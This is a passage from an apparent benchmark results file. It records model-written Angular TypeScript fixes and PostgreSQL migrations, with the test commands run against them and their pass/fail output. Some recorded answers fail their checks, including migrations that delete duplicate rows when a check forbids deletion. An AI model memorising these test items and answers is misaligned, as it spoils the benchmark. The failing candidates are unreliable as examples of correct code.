+            "response_excerpt": "```ts\nimport { Injectable, computed, signal } from '@angular/core';\n\nexport interface CartItem {\n  id: string;\n  price: number; // in cents\n  quantity: number;\n}\n\n/**\n * Signal-based shopping cart. `total` must always reflect the current sum\n * of price * quantity across all items, recomputed reactively whenever\n * items change.\n */\n@Injectable({ providedIn: 'root' })\nexport class ShoppingCart {\n  private readonly _items = signal<CartItem[]>([]);\n  readonly items = this._items.asReadonly();\n\n  readonly total = computed(() =>\n    this._items().reduce((sum, item) => sum + item.price * item.quantity, 0)\n  );\n\n  addItem(item: CartItem): void {\n    this._items.update((items) => [...items, item]);\n  }\n\n  removeItem(id: string): void {\n    this._items.update((items) => items.filter((i) => i.id !== id));\n  }\n}\n```",
+            "candidate_ts": "import { Injectable, computed, signal } from '@angular/core';\n\nexport interface CartItem {\n  id: string;\n  price: number; // in cents\n  quantity: number;\n}\n\n/**\n * Signal-based shopping cart. `total` must always reflect the current sum\n * of price * quantity across all items, recomputed reactively whenever\n * items change.\n */\n@Injectable({ providedIn: 'root' })\nexport class ShoppingCart {\n  private readonly _items = signal<CartItem[]>([]);\n  readonly items = this._items.asReadonly();\n\n  readonly total = computed(() =>\n    this._items().reduce((sum, item) => sum + item.price * item.quantity, 0)\n  );\n\n  addItem(item: CartItem): void {\n    this._items.update((items) => [...items, item]);\n  }\n\n  removeItem(id: string): void {\n    this._items.update((items) => items.filter((i) => i.id !== id));\n  }\n}\n",
+            "candidate_length": 808,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/shopping-cart.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 1,
+              "output_tail": "       |                        ^\n     25|   });\n     26|\n\n\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af[3/4]\u23af\n\n FAIL  |base| src/app/bugs/shopping-cart.spec.ts > ShoppingCart > recomputes the total after removing an item\nAssertionError: expected [Function computed] to be 300 // Object.is equality\n\n- Expected:\n300\n\n+ Received:\n[Function computed]\n\n \u276f src/app/bugs/shopping-cart.spec.ts:31:24\n     29|     cart.addItem({ id: 'b', price: 300, quantity: 1 });\n     30|     cart.removeItem('a');\n     31|     expect(cart.total).toBe(300);\n       |                        ^\n     32|   });\n     33| });\n\n\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af[4/4]\u23af\n"
+            }
+          }
+        },
+        {
+          "id": "04-password-match-validator",
+          "passed": true,
+          "elapsed_s": 3.4,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-password-match-validator",
+            "category": "ts-angular",
+            "file_name": "password-match.validator.ts",
+            "spec_name": "password-match.validator.spec.ts",
+            "response_length": 1078,
+            "response_excerpt": "```ts\nimport { AbstractControl, ValidationErrors, ValidatorFn } from '@angular/forms';\n\n/**\n * A cross-field validator to be applied at the FormGroup level, checking\n * that the 'password' and 'confirmPassword' controls have matching\n * values. Should set a `passwordMismatch` error on the confirmPassword\n * control when they differ, and clear it when they match.\n */\nexport function passwordMatchValidator(): ValidatorFn {\n  return (group: AbstractControl): ValidationErrors | null => {\n    const password = group.get('password');\n    const confirmPassword = group.get('confirmPassword');\n    if (!password || !confirmPassword) {\n      return null;\n    }\n\n    if (password.value !== confirmPassword.value) {\n      confirmPassword.setErrors({ passwordMismatch: true });\n      return { passwordMismatch: true };\n    }\n\n    if (confirmPassword.hasError('passwordMismatch')) {\n      const errors = { ...confirmPassword.errors };\n      delete errors['passwordMismatch'];\n      confirmPassword.setErrors(Object.keys(errors).length ? errors : null);\n    }\n    return null;\n  };\n}\n```",
+            "candidate_ts": "import { AbstractControl, ValidationErrors, ValidatorFn } from '@angular/forms';\n\n/**\n * A cross-field validator to be applied at the FormGroup level, checking\n * that the 'password' and 'confirmPassword' controls have matching\n * values. Should set a `passwordMismatch` error on the confirmPassword\n * control when they differ, and clear it when they match.\n */\nexport function passwordMatchValidator(): ValidatorFn {\n  return (group: AbstractControl): ValidationErrors | null => {\n    const password = group.get('password');\n    const confirmPassword = group.get('confirmPassword');\n    if (!password || !confirmPassword) {\n      return null;\n    }\n\n    if (password.value !== confirmPassword.value) {\n      confirmPassword.setErrors({ passwordMismatch: true });\n      return { passwordMismatch: true };\n    }\n\n    if (confirmPassword.hasError('passwordMismatch')) {\n      const errors = { ...confirmPassword.errors };\n      delete errors['passwordMismatch'];\n      confirmPassword.setErrors(Object.keys(errors).length ? errors : null);\n    }\n    return null;\n  };\n}\n",
+            "candidate_length": 1069,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/password-match.validator.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "05-ticker-component",
+          "passed": true,
+          "elapsed_s": 3.0,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-ticker-component",
+            "category": "ts-angular",
+            "file_name": "ticker.component.ts",
+            "spec_name": "ticker.component.spec.ts",
+            "response_length": 952,
+            "response_excerpt": "```ts\nimport { Component, OnDestroy, OnInit, signal } from '@angular/core';\nimport { Subscription, interval } from 'rxjs';\n\n/**\n * Displays a tick counter that increments once per second while the\n * component is alive. The subscription to the ticking interval MUST be\n * torn down when the component is destroyed -- otherwise the interval\n * keeps firing and updating state forever, leaking memory/CPU for every\n * instance ever created (a very common Angular component bug).\n */\n@Component({\n  selector: 'app-ticker',\n  standalone: true,\n  template: `<span>{{ count() }}</span>`,\n})\nexport class TickerComponent implements OnInit, OnDestroy {\n  readonly count = signal(0);\n\n  private subscription?: Subscription;\n\n  ngOnInit(): void {\n    this.subscription = interval(1000).subscribe(() => {\n      this.count.update((c) => c + 1);\n    });\n  }\n\n  ngOnDestroy(): void {\n    this.subscription?.unsubscribe();\n    this.subscription = undefined;\n  }\n}\n```",
+            "candidate_ts": "import { Component, OnDestroy, OnInit, signal } from '@angular/core';\nimport { Subscription, interval } from 'rxjs';\n\n/**\n * Displays a tick counter that increments once per second while the\n * component is alive. The subscription to the ticking interval MUST be\n * torn down when the component is destroyed -- otherwise the interval\n * keeps firing and updating state forever, leaking memory/CPU for every\n * instance ever created (a very common Angular component bug).\n */\n@Component({\n  selector: 'app-ticker',\n  standalone: true,\n  template: `<span>{{ count() }}</span>`,\n})\nexport class TickerComponent implements OnInit, OnDestroy {\n  readonly count = signal(0);\n\n  private subscription?: Subscription;\n\n  ngOnInit(): void {\n    this.subscription = interval(1000).subscribe(() => {\n      this.count.update((c) => c + 1);\n    });\n  }\n\n  ngOnDestroy(): void {\n    this.subscription?.unsubscribe();\n    this.subscription = undefined;\n  }\n}\n",
+            "candidate_length": 943,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/ticker.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "06-todo-list-component",
+          "passed": true,
+          "elapsed_s": 3.4,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-todo-list-component",
+            "category": "ts-angular",
+            "file_name": "todo-list.component.ts",
+            "spec_name": "todo-list.component.spec.ts",
+            "response_length": 1428,
+            "response_excerpt": "```ts\nimport { ChangeDetectionStrategy, Component, EventEmitter, Input, Output } from '@angular/core';\n\nexport interface Todo {\n  id: number;\n  text: string;\n  done: boolean;\n}\n\n/**\n * An OnPush component that displays a list of todos and lets the parent\n * toggle one via `toggle`. Because it runs OnPush, Angular only checks\n * this component for changes when one of its @Input() REFERENCES changes\n * (or a signal/event fires) -- mutating the existing array/object in\n * place is not enough to trigger a re-render from a parent's perspective,\n * and (worse here) corrupts the parent's original array unexpectedly.\n *\n * Therefore toggling produces a brand new array (with a new object for the\n * toggled todo) and emits that new reference, leaving the input untouched.\n */\n@Component({\n  selector: 'app-todo-list',\n  standalone: true,\n  changeDetection: ChangeDetectionStrategy.OnPush,\n  template: `\n    @for (todo of todos; track todo.id) {\n      <label>\n        <input type=\"checkbox\" [checked]=\"todo.done\" (change)=\"onToggle(todo.id)\" />\n        {{ todo.text }}\n      </label>\n    }\n  `,\n})\nexport class TodoListComponent {\n  @Input() todos: Todo[] = [];\n  @Output() toggle = new EventEmitter<Todo[]>();\n\n  onToggle(id: number): void {\n    const updated = this.todos.map((todo) =>\n      todo.id === id ? { ...todo, done: !todo.done } : { ...todo },\n    );\n    this.todos = updated;\n    this.toggle.emit(updated);\n  }\n}\n```",
+            "candidate_ts": "import { ChangeDetectionStrategy, Component, EventEmitter, Input, Output } from '@angular/core';\n\nexport interface Todo {\n  id: number;\n  text: string;\n  done: boolean;\n}\n\n/**\n * An OnPush component that displays a list of todos and lets the parent\n * toggle one via `toggle`. Because it runs OnPush, Angular only checks\n * this component for changes when one of its @Input() REFERENCES changes\n * (or a signal/event fires) -- mutating the existing array/object in\n * place is not enough to trigger a re-render from a parent's perspective,\n * and (worse here) corrupts the parent's original array unexpectedly.\n *\n * Therefore toggling produces a brand new array (with a new object for the\n * toggled todo) and emits that new reference, leaving the input untouched.\n */\n@Component({\n  selector: 'app-todo-list',\n  standalone: true,\n  changeDetection: ChangeDetectionStrategy.OnPush,\n  template: `\n    @for (todo of todos; track todo.id) {\n      <label>\n        <input type=\"checkbox\" [checked]=\"todo.done\" (change)=\"onToggle(todo.id)\" />\n        {{ todo.text }}\n      </label>\n    }\n  `,\n})\nexport class TodoListComponent {\n  @Input() todos: Todo[] = [];\n  @Output() toggle = new EventEmitter<Todo[]>();\n\n  onToggle(id: number): void {\n    const updated = this.todos.map((todo) =>\n      todo.id === id ? { ...todo, done: !todo.done } : { ...todo },\n    );\n    this.todos = updated;\n    this.toggle.emit(updated);\n  }\n}\n",
+            "candidate_length": 1419,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/todo-list.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "07-counter-display-component",
+          "passed": true,
+          "elapsed_s": 2.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-counter-display-component",
+            "category": "ts-angular",
+            "file_name": "counter-display.component.ts",
+            "spec_name": "counter-display.component.spec.ts",
+            "response_length": 611,
+            "response_excerpt": "```ts\nimport { Component } from '@angular/core';\nimport { CounterService } from './counter.service';\n\n/**\n * Displays and increments the shared app-wide counter. Every instance of\n * this component (e.g. two siblings on the same page) must read/write the\n * SAME underlying counter, since CounterService is `providedIn: 'root'`.\n */\n@Component({\n  selector: 'app-counter-display',\n  standalone: true,\n  template: `\n    <button (click)=\"counter.increment()\">+1</button>\n    <span>{{ counter.count() }}</span>\n  `,\n})\nexport class CounterDisplayComponent {\n  constructor(readonly counter: CounterService) {}\n}\n```",
+            "candidate_ts": "import { Component } from '@angular/core';\nimport { CounterService } from './counter.service';\n\n/**\n * Displays and increments the shared app-wide counter. Every instance of\n * this component (e.g. two siblings on the same page) must read/write the\n * SAME underlying counter, since CounterService is `providedIn: 'root'`.\n */\n@Component({\n  selector: 'app-counter-display',\n  standalone: true,\n  template: `\n    <button (click)=\"counter.increment()\">+1</button>\n    <span>{{ counter.count() }}</span>\n  `,\n})\nexport class CounterDisplayComponent {\n  constructor(readonly counter: CounterService) {}\n}\n",
+            "candidate_length": 602,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/counter-display.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "08-batch-processor",
+          "passed": true,
+          "elapsed_s": 3.0,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-batch-processor",
+            "category": "ts-angular",
+            "file_name": "batch-processor.ts",
+            "spec_name": "batch-processor.spec.ts",
+            "response_length": 594,
+            "response_excerpt": "```ts\n/**\n * Processes a list of items one at a time by calling an async\n * `processOne` function for each, collecting all results in the same\n * order as the input. If any item fails, the whole batch should fail\n * (reject) with that error -- partial/incomplete results must never be\n * returned as if the batch succeeded.\n */\nexport async function processBatch<T, R>(\n  items: T[],\n  processOne: (item: T) => Promise<R>,\n): Promise<R[]> {\n  const results: R[] = [];\n  for (const item of items) {\n    const result = await processOne(item);\n    results.push(result);\n  }\n  return results;\n}\n```",
+            "candidate_ts": "/**\n * Processes a list of items one at a time by calling an async\n * `processOne` function for each, collecting all results in the same\n * order as the input. If any item fails, the whole batch should fail\n * (reject) with that error -- partial/incomplete results must never be\n * returned as if the batch succeeded.\n */\nexport async function processBatch<T, R>(\n  items: T[],\n  processOne: (item: T) => Promise<R>,\n): Promise<R[]> {\n  const results: R[] = [];\n  for (const item of items) {\n    const result = await processOne(item);\n    results.push(result);\n  }\n  return results;\n}\n",
+            "candidate_length": 585,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/batch-processor.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": [
+        "\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af[3/4]\u23af",
+        " FAIL  |base| src/app/bugs/shopping-cart.spec.ts > ShoppingCart > recomputes the total after removing an item",
+        "AssertionError: expected [Function computed] to be 300 // Object.is equality",
+        "- Expected:",
+        "300",
+        "+ Received:",
+        "[Function computed]",
+        " \u276f src/app/bugs/shopping-cart.spec.ts:31:24",
+        "\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af\u23af[4/4]\u23af"
+      ]
+    },
+    {
+      "category": "sql-migrations",
+      "n_pass": 4,
+      "n_total": 6,
+      "wall_s": 9.963493585586548,
+      "returncode": 1,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-add-column-not-null",
+          "passed": true,
+          "elapsed_s": 1.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "01-add-column-not-null",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/01-add-column-not-null",
+            "response_length": 685,
+            "response_excerpt": "```sql\n-- Add shipping_status with a default so existing rows are backfilled\n-- (a bare \"ADD COLUMN ... NOT NULL\" fails on a non-empty table).\nALTER TABLE orders\n    ADD COLUMN IF NOT EXISTS shipping_status TEXT NOT NULL DEFAULT 'pending';\n\n-- Ensure the default is in place for future rows (idempotent).\nALTER TABLE orders\n    ALTER COLUMN shipping_status SET DEFAULT 'pending';\n\n-- Constrain allowed values; re-create deterministically so re-runs are safe.\nALTER TABLE orders DROP CONSTRAINT IF EXISTS orders_shipping_status_check;\nALTER TABLE orders\n    ADD CONSTRAINT orders_shipping_status_check\n    CHECK (shipping_status IN ('pending', 'shipped', 'delivered', 'cancelled'));\n```",
+            "candidate_sql": "-- Add shipping_status with a default so existing rows are backfilled\n-- (a bare \"ADD COLUMN ... NOT NULL\" fails on a non-empty table).\nALTER TABLE orders\n    ADD COLUMN IF NOT EXISTS shipping_status TEXT NOT NULL DEFAULT 'pending';\n\n-- Ensure the default is in place for future rows (idempotent).\nALTER TABLE orders\n    ALTER COLUMN shipping_status SET DEFAULT 'pending';\n\n-- Constrain allowed values; re-create deterministically so re-runs are safe.\nALTER TABLE orders DROP CONSTRAINT IF EXISTS orders_shipping_status_check;\nALTER TABLE orders\n    ADD CONSTRAINT orders_shipping_status_check\n    CHECK (shipping_status IN ('pending', 'shipped', 'delivered', 'cancelled'));\n",
+            "candidate_length": 675,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/01-add-column-not-null",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "02-unique-constraint-dupes",
+          "passed": false,
+          "elapsed_s": 2.5,
+          "reasons": [
+            "verify.sh failed (exit 1):",
+            "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes =="
+          ],
+          "artifact": {
+            "task_id": "02-unique-constraint-dupes",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes",
+            "response_length": 639,
+            "response_excerpt": "```sql\nBEGIN;\n\n-- The existing data contains duplicate email addresses (e.g. 'alice@example.com'\n-- on ids 1 and 3), which makes a plain UNIQUE constraint fail.\n-- Collapse the duplicates first, deterministically keeping the oldest row\n-- (lowest id) for each email address.\nDELETE FROM users AS d\nUSING users AS k\nWHERE d.email = k.email\n  AND d.id > k.id;\n\n-- Add the constraint idempotently: PostgreSQL has no \"ADD CONSTRAINT IF NOT\n-- EXISTS\", so drop any previously created version of it first.\nALTER TABLE users DROP CONSTRAINT IF EXISTS users_email_key;\n\nALTER TABLE users ADD CONSTRAINT users_email_key UNIQUE (email);\n\nCOMMIT;\n```",
+            "candidate_sql": "BEGIN;\n\n-- The existing data contains duplicate email addresses (e.g. 'alice@example.com'\n-- on ids 1 and 3), which makes a plain UNIQUE constraint fail.\n-- Collapse the duplicates first, deterministically keeping the oldest row\n-- (lowest id) for each email address.\nDELETE FROM users AS d\nUSING users AS k\nWHERE d.email = k.email\n  AND d.id > k.id;\n\n-- Add the constraint idempotently: PostgreSQL has no \"ADD CONSTRAINT IF NOT\n-- EXISTS\", so drop any previously created version of it first.\nALTER TABLE users DROP CONSTRAINT IF EXISTS users_email_key;\n\nALTER TABLE users ADD CONSTRAINT users_email_key UNIQUE (email);\n\nCOMMIT;\n",
+            "candidate_length": 629,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes",
+                "up.candidate.sql"
+              ],
+              "returncode": 1,
+              "output_tail": "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes ==\n== Migration file: up.candidate.sql ==\nCREATE DATABASE\n-- Applying seed.sql --\nCREATE TABLE\nINSERT 0 4\n-- Applying up.candidate.sql (dry-run of the migration under test) --\nBEGIN\nDELETE 1\nALTER TABLE\nALTER TABLE\nCOMMIT\n-- Running check.sql --\nno_rows_deleted|f\nunique_constraint_exists|t\nduplicate_insert_rejected|t\nFAIL: check 'no_rows_deleted' returned 'f' (expected 't')\npsql:/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes/up.candidate.sql:14: NOTICE:  constraint \"users_email_key\" of relation \"users\" does not exist, skipping"
+            }
+          }
+        },
+        {
+          "id": "03-rename-column-view",
+          "passed": true,
+          "elapsed_s": 1.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "03-rename-column-view",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/03-rename-column-view",
+            "response_length": 1284,
+            "response_excerpt": "```sql\n-- The view low_stock_products depends on products.qty, so the column cannot be\n-- dropped while the view exists. Instead of dropping (which loses data), rename\n-- the column, then recreate the view on top of the new name.\n\nDROP VIEW IF EXISTS low_stock_products;\n\nDO $$\nBEGIN\n    IF EXISTS (\n        SELECT 1\n        FROM information_schema.columns\n        WHERE table_schema = 'public'\n          AND table_name = 'products'\n          AND column_name = 'qty'\n    ) THEN\n        -- Preserve existing data by renaming rather than dropping/re-adding.\n        ALTER TABLE products RENAME COLUMN qty TO quantity_in_stock;\n    END IF;\n\n    IF NOT EXISTS (\n        SELECT 1\n        FROM information_schema.columns\n        WHERE table_schema = 'public'\n          AND table_name = 'products'\n          AND column_name = 'quantity_in_stock'\n    ) THEN\n        ALTER TABLE products ADD COLUMN quantity_in_stock INTEGER NOT NULL DEFAULT 0;\n    END IF;\nEND\n$$;\n\n-- Ensure future rows get a sensible default and cannot be NULL.\nALTER TABLE products ALTER COLUMN quantity_in_stock SET DEFAULT 0;\nALTER TABLE products ALTER COLUMN quantity_in_stock SET NOT NULL;\n\nCREATE VIEW low_stock_products AS\n    SELECT id, name, quantity_in_stock\n    FROM products\n    WHERE quantity_in_stock < 10;\n```",
+            "candidate_sql": "-- The view low_stock_products depends on products.qty, so the column cannot be\n-- dropped while the view exists. Instead of dropping (which loses data), rename\n-- the column, then recreate the view on top of the new name.\n\nDROP VIEW IF EXISTS low_stock_products;\n\nDO $$\nBEGIN\n    IF EXISTS (\n        SELECT 1\n        FROM information_schema.columns\n        WHERE table_schema = 'public'\n          AND table_name = 'products'\n          AND column_name = 'qty'\n    ) THEN\n        -- Preserve existing data by renaming rather than dropping/re-adding.\n        ALTER TABLE products RENAME COLUMN qty TO quantity_in_stock;\n    END IF;\n\n    IF NOT EXISTS (\n        SELECT 1\n        FROM information_schema.columns\n        WHERE table_schema = 'public'\n          AND table_name = 'products'\n          AND column_name = 'quantity_in_stock'\n    ) THEN\n        ALTER TABLE products ADD COLUMN quantity_in_stock INTEGER NOT NULL DEFAULT 0;\n    END IF;\nEND\n$$;\n\n-- Ensure future rows get a sensible default and cannot be NULL.\nALTER TABLE products ALTER COLUMN quantity_in_stock SET DEFAULT 0;\nALTER TABLE products ALTER COLUMN quantity_in_stock SET NOT NULL;\n\nCREATE VIEW low_stock_products AS\n    SELECT id, name, quantity_in_stock\n    FROM products\n    WHERE quantity_in_stock < 10;\n",
+            "candidate_length": 1274,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/03-rename-column-view",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "04-non-idempotent-migration",
+          "passed": true,
+          "elapsed_s": 1.4,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-non-idempotent-migration",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/04-non-idempotent-migration",
+            "response_length": 352,
+            "response_excerpt": "```sql\nALTER TABLE accounts ADD COLUMN IF NOT EXISTS is_active BOOLEAN NOT NULL DEFAULT true;\n\nCREATE INDEX IF NOT EXISTS idx_accounts_is_active ON accounts (is_active);\n\nCREATE TABLE IF NOT EXISTS account_tiers (\n    name TEXT PRIMARY KEY\n);\n\nINSERT INTO account_tiers (name) VALUES ('free'), ('pro'), ('enterprise')\nON CONFLICT (name) DO NOTHING;\n```",
+            "candidate_sql": "ALTER TABLE accounts ADD COLUMN IF NOT EXISTS is_active BOOLEAN NOT NULL DEFAULT true;\n\nCREATE INDEX IF NOT EXISTS idx_accounts_is_active ON accounts (is_active);\n\nCREATE TABLE IF NOT EXISTS account_tiers (\n    name TEXT PRIMARY KEY\n);\n\nINSERT INTO account_tiers (name) VALUES ('free'), ('pro'), ('enterprise')\nON CONFLICT (name) DO NOTHING;\n",
+            "candidate_length": 342,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/04-non-idempotent-migration",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "05-fk-missing-unique-target",
+          "passed": false,
+          "elapsed_s": 2.0,
+          "reasons": [
+            "verify.sh failed (exit 1):",
+            "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target =="
+          ],
+          "artifact": {
+            "task_id": "05-fk-missing-unique-target",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target",
+            "response_length": 1030,
+            "response_excerpt": "```sql\n-- Add the new column (idempotent)\nALTER TABLE shipments ADD COLUMN IF NOT EXISTS warehouse_code TEXT;\n\n-- warehouses.code is meant to be a unique business code, but nothing enforces it.\n-- A foreign key must reference a unique (or primary key) column, so first remove\n-- any duplicate codes (keeping the oldest row for each code) and then add the\n-- unique constraint/index.\nDELETE FROM warehouses w\nUSING warehouses w2\nWHERE w.code = w2.code\n  AND w.id > w2.id;\n\nCREATE UNIQUE INDEX IF NOT EXISTS warehouses_code_key ON warehouses (code);\n\n-- (Re)create the foreign key, idempotently\nALTER TABLE shipments DROP CONSTRAINT IF EXISTS fk_shipments_warehouse_code;\n\nALTER TABLE shipments\n    ADD CONSTRAINT fk_shipments_warehouse_code\n    FOREIGN KEY (warehouse_code) REFERENCES warehouses (code);\n\n-- Existing shipments have no warehouse association yet, so the column stays\n-- nullable (no data loss); new rows can be validated/backfilled by application\n-- logic or a later migration once the owning warehouse is known.\n```",
+            "candidate_sql": "-- Add the new column (idempotent)\nALTER TABLE shipments ADD COLUMN IF NOT EXISTS warehouse_code TEXT;\n\n-- warehouses.code is meant to be a unique business code, but nothing enforces it.\n-- A foreign key must reference a unique (or primary key) column, so first remove\n-- any duplicate codes (keeping the oldest row for each code) and then add the\n-- unique constraint/index.\nDELETE FROM warehouses w\nUSING warehouses w2\nWHERE w.code = w2.code\n  AND w.id > w2.id;\n\nCREATE UNIQUE INDEX IF NOT EXISTS warehouses_code_key ON warehouses (code);\n\n-- (Re)create the foreign key, idempotently\nALTER TABLE shipments DROP CONSTRAINT IF EXISTS fk_shipments_warehouse_code;\n\nALTER TABLE shipments\n    ADD CONSTRAINT fk_shipments_warehouse_code\n    FOREIGN KEY (warehouse_code) REFERENCES warehouses (code);\n\n-- Existing shipments have no warehouse association yet, so the column stays\n-- nullable (no data loss); new rows can be validated/backfilled by application\n-- logic or a later migration once the owning warehouse is known.\n",
+            "candidate_length": 1020,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target",
+                "up.candidate.sql"
+              ],
+              "returncode": 1,
+              "output_tail": "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target ==\n== Migration file: up.candidate.sql ==\nCREATE DATABASE\n-- Applying seed.sql --\nCREATE TABLE\nINSERT 0 2\nCREATE TABLE\n-- Applying up.candidate.sql (dry-run of the migration under test) --\nALTER TABLE\nDELETE 0\nCREATE INDEX\nALTER TABLE\nALTER TABLE\n-- Running check.sql --\nwarehouses_code_is_unique|f\nfk_exists|t\nvalid_fk_insert_succeeds|t\ninvalid_fk_insert_rejected|t\nFAIL: check 'warehouses_code_is_unique' returned 'f' (expected 't')\npsql:/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target/up.candidate.sql:16: NOTICE:  constraint \"fk_shipments_warehouse_code\" of relation \"shipments\" does not exist, skipping"
+            }
+          }
+        },
+        {
+          "id": "06-bad-backfill-update",
+          "passed": true,
+          "elapsed_s": 0.8,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-bad-backfill-update",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/06-bad-backfill-update",
+            "response_length": 140,
+            "response_excerpt": "```sql\nUPDATE orders\nSET discount_percent = discount_codes.percent\nFROM discount_codes\nWHERE orders.discount_code = discount_codes.code;\n```",
+            "candidate_sql": "UPDATE orders\nSET discount_percent = discount_codes.percent\nFROM discount_codes\nWHERE orders.discount_code = discount_codes.code;\n",
+            "candidate_length": 130,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/06-bad-backfill-update",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        }
+      ],
+      "artifact_count": 6,
+      "logs": [
+        "== Migration file: up.candidate.sql ==",
+        "CREATE DATABASE",
+        "-- Applying seed.sql --",
+        "CREATE TABLE",
+        "INSERT 0 4",
+        "-- Applying up.candidate.sql (dry-run of the migration under test) --",
+        "BEGIN",
+        "DELETE 1",
+        "ALTER TABLE",
+        "ALTER TABLE",
+        "COMMIT",
+        "-- Running check.sql --",
+        "no_rows_deleted|f",
+        "unique_constraint_exists|t",
+        "duplicate_insert_rejected|t",
+        "FAIL: check 'no_rows_deleted' returned 'f' (expected 't')",
+        "psql:/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes/up.candidate.sql:14: NOTICE:  constraint \"users_email_key\" of relation \"users\" does not exist, skipping",
+        "== Migration file: up.candidate.sql ==",
+        "CREATE DATABASE",
+        "-- Applying seed.sql --",
+        "CREATE TABLE",
+        "INSERT 0 2",
+        "CREATE TABLE",
+        "-- Applying up.candidate.sql (dry-run of the migration under test) --",
+        "ALTER TABLE",
+        "DELETE 0",
+        "CREATE INDEX",
+        "ALTER TABLE",
+        "ALTER TABLE",
+        "-- Running check.sql --",
+        "warehouses_code_is_unique|f",
+        "fk_exists|t",
